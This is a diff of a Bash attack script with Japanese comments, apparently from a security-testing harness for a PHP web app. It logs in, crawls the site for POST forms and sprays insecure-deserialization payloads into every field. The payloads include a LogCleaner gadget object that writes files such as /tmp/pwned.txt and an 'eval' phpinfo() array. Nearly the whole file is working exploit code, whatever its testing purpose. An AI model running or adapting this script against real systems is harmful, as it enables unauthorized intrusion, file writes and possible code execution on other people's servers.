@@ -1,6 +1,6 @@
 #!/bin/bash
 # 安全でないデシリアライゼーション
-# ワークフロー申請の form_data に PHP シリアライズ形式のペイロードを送信
+# クロールで発見したPOSTフォームのフィールドにシリアライズペイロードを送信
 
 source "$(dirname "$0")/common.sh"
 
@@ -13,73 +13,92 @@ log "ログイン: $EMAIL"
 login "$EMAIL" "$PASS" > /dev/null
 sleep_delay
 
-# ワークフローテンプレートを取得
-log "ワークフローテンプレートを確認..."
-TEMPLATES=$(get "/workflow/templates")
-TEMPLATE_ID=$(echo "$TEMPLATES" | grep -oP '/workflow/applications/create/\K\d+' | head -1)
-if [ -z "$TEMPLATE_ID" ]; then
-    warn "テンプレートが見つからない。テンプレートを作成..."
-    CSRF=$(get_csrf "/workflow/templates/create")
-    curl -s -o /dev/null \
+# Step1: クロールしてPOSTフォームを発見
+log "Step1: サイトをクロールしてPOSTフォームを発見..."
+if [ ! -f "$DISCOVERED_URLS" ]; then
+    crawl_site
+fi
+
+POST_ENDPOINTS=()
+log "Step2: POSTフォームとそのフィールドを収集..."
+while IFS= read -r path; do
+    BODY=$(get "$path")
+    HAS_POST=$(echo "$BODY" | grep -ciE '<form[^>]+method=["\']?post["\']?')
+    if [ "$HAS_POST" -gt 0 ]; then
+        ACTION=$(echo "$BODY" | grep -oP '<form[^>]+method=["\']?post["\']?[^>]*>' | grep -oP 'action="\K/[^"]+' | head -1)
+        FIELDS=$(echo "$BODY" | grep -oP '<(input|textarea)[^>]+name="\K[^"]+' | sort -u | tr '\n' ' ')
+        ok "POSTフォーム発見: $path → action=$ACTION fields=[$FIELDS]"
+        # form_data / data / payload / content 系のフィールドがあるものを優先
+        if echo "$FIELDS" | grep -qiE "form_data|payload|data|content|body|value"; then
+            ok "  → シリアライズ候補フィールドあり"
+            [ -n "$ACTION" ] && POST_ENDPOINTS+=("$ACTION|$path") || POST_ENDPOINTS+=("$path|$path")
+        fi
+    fi
+    sleep 0.1
+done < <(head -50 "$DISCOVERED_URLS" 2>/dev/null)
+sleep_delay
+
+# クロールで見つからなければワークフロー申請をフォールバックで試す
+if [ ${#POST_ENDPOINTS[@]} -eq 0 ]; then
+    log "クロールで未発見。ワークフロー申請エンドポイントを試行..."
+    TEMPLATES_BODY=$(get "/workflow/templates")
+    TEMPLATE_ID=$(echo "$TEMPLATES_BODY" | grep -oP '/workflow/applications/create/\K\d+' | head -1)
+    if [ -n "$TEMPLATE_ID" ]; then
+        ok "テンプレートID: $TEMPLATE_ID"
+        POST_ENDPOINTS+=("/workflow/applications|/workflow/applications/create/$TEMPLATE_ID")
+    else
+        warn "テンプレートなし"
+    fi
+fi
+sleep_delay
+
+# シリアライズペイロード
+PAYLOADS=(
+    'O:22:"App\Support\LogCleaner":2:{s:7:"logPath";s:15:"/tmp/pwned.txt";s:6:"action";s:6:"rotate";}'
+    'a:2:{s:4:"type";s:4:"eval";s:4:"data";s:10:"phpinfo();";}'
+    'O:8:"stdClass":1:{s:4:"test";s:4:"data";}'
+)
+
+# Step3: 発見したフォームの各フィールドにペイロードを送信
+for entry in $(printf '%s\n' "${POST_ENDPOINTS[@]}" | sort -u | head -5); do
+    POST_ACTION=$(echo "$entry" | cut -d'|' -f1)
+    FORM_PAGE=$(echo "$entry" | cut -d'|' -f2)
+    log "対象: $POST_ACTION (フォームページ: $FORM_PAGE)"
+
+    BODY=$(get "$FORM_PAGE")
+    CSRF=$(echo "$BODY" | grep -oP 'name="_token" value="\K[^"]+' | head -1)
+    [ -z "$CSRF" ] && CSRF=$(get_csrf "/dashboard")
+
+    # フォームの全フィールド名を取得
+    ALL_FIELDS=$(echo "$BODY" | grep -oP '<(input|textarea|select)[^>]+name="\K[^"]+' | grep -v "_token" | sort -u)
+    ok "フィールド: $(echo "$ALL_FIELDS" | tr '\n' ' ')"
+
+    # 通常のリクエストをまず送信（ベースライン）
+    NORMAL_DATA="_token=$CSRF"
+    for field in $ALL_FIELDS; do
+        NORMAL_DATA="${NORMAL_DATA}&${field}=normal_value"
+    done
+    NORMAL_STATUS=$(curl -s -o /dev/null -w "%{http_code}" \
         -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
-        -X POST "$BASE_URL/workflow/templates" \
-        -d "_token=${CSRF}&name=テスト申請&description=テスト&fields[0][name]=field1&fields[0][type]=text&fields[0][label]=フィールド1"
-    TEMPLATES=$(get "/workflow/templates")
-    TEMPLATE_ID=$(echo "$TEMPLATES" | grep -oP '/workflow/applications/create/\K\d+' | head -1)
-fi
-ok "テンプレート ID: $TEMPLATE_ID"
-sleep_delay
+        -X POST "$BASE_URL$POST_ACTION" \
+        -d "$NORMAL_DATA")
+    ok "通常リクエスト: HTTP $NORMAL_STATUS"
+    sleep_delay
 
-# 承認者 ID を取得
-USERS=$(get "/users")
-APPROVER_ID=$(echo "$USERS" | grep -oP '/users/\K\d+' | grep -v "^1$" | head -1)
-[ -z "$APPROVER_ID" ] && APPROVER_ID=2
-ok "承認者 ID: $APPROVER_ID"
-sleep_delay
-
-# Step1: 通常の申請（正常ケース）
-log "Step1: 通常のワークフロー申請..."
-CSRF=$(get_csrf "/workflow/applications/create/$TEMPLATE_ID")
-STATUS=$(curl -s -o /dev/null -w "%{http_code}" \
-    -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
-    -X POST "$BASE_URL/workflow/applications" \
-    -d "_token=${CSRF}&template_id=${TEMPLATE_ID}&approver_id=${APPROVER_ID}&action=draft&form_data[field1]=normal+value")
-ok "通常申請: HTTP $STATUS"
-sleep_delay
-
-# Step2: PHP シリアライズ形式のペイロード（LogCleaner ガジェット）
-log "Step2: LogCleaner ガジェットを含む PHP serialize ペイロードを送信..."
-# O:22:"App\Support\LogCleaner":2:{s:7:"logPath";s:15:"/tmp/pwned.txt";s:6:"action";s:6:"rotate";}
-# 注: これをフォームデータとして form_data フィールドに直接文字列で送信
-PAYLOAD='O:22:"App\Support\LogCleaner":2:{s:7:"logPath";s:15:"/tmp/pwned.txt";s:6:"action";s:6:"rotate";}'
-
-CSRF=$(get_csrf "/workflow/applications/create/$TEMPLATE_ID")
-STATUS=$(curl -s -o /dev/null -w "%{http_code}" \
-    -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
-    -X POST "$BASE_URL/workflow/applications" \
-    -d "_token=${CSRF}&template_id=${TEMPLATE_ID}&approver_id=${APPROVER_ID}&action=draft" \
-    --data-urlencode "form_data=$PAYLOAD")
-ok "デシリアライゼーションペイロード送信: HTTP $STATUS"
-sleep_delay
-
-# Step3: 申請詳細ページを閲覧してデシリアライゼーションを発火
-log "Step3: 申請詳細ページを閲覧（デシリアライゼーション発火）..."
-APPS=$(get "/workflow/applications")
-APP_ID=$(echo "$APPS" | grep -oP '/workflow/applications/\K\d+' | tail -1)
-if [ -n "$APP_ID" ]; then
-    RESP=$(get "/workflow/applications/$APP_ID")
-    ok "申請詳細を閲覧: ID=$APP_ID"
-fi
-
-# Step4: より危険なペイロード（ファイル書き込み）
-log "Step4: ファイル書き込みを行うペイロード..."
-PAYLOAD2='O:22:"App\Support\LogCleaner":2:{s:7:"logPath";s:25:"/tmp/attacker_marker.txt";s:6:"action";s:6:"rotate";}'
-CSRF=$(get_csrf "/workflow/applications/create/$TEMPLATE_ID")
-curl -s -o /dev/null \
-    -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
-    -X POST "$BASE_URL/workflow/applications" \
-    -d "_token=${CSRF}&template_id=${TEMPLATE_ID}&approver_id=${APPROVER_ID}&action=submit" \
-    --data-urlencode "form_data=$PAYLOAD2"
-ok "ファイル書き込みペイロード送信完了"
+    # 各フィールドにシリアライズペイロードを送信
+    for field in $ALL_FIELDS; do
+        for payload in "${PAYLOADS[@]}"; do
+            CSRF=$(get_csrf "$FORM_PAGE")
+            STATUS=$(curl -s -o /dev/null -w "%{http_code}" \
+                -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
+                -X POST "$BASE_URL$POST_ACTION" \
+                -d "_token=$CSRF" \
+                --data-urlencode "${field}=${payload}")
+            ok "payload → ${field}: HTTP $STATUS"
+            sleep 0.3
+        done
+    done
+    sleep_delay
+done
 
 log "デシリアライゼーション攻撃完了"
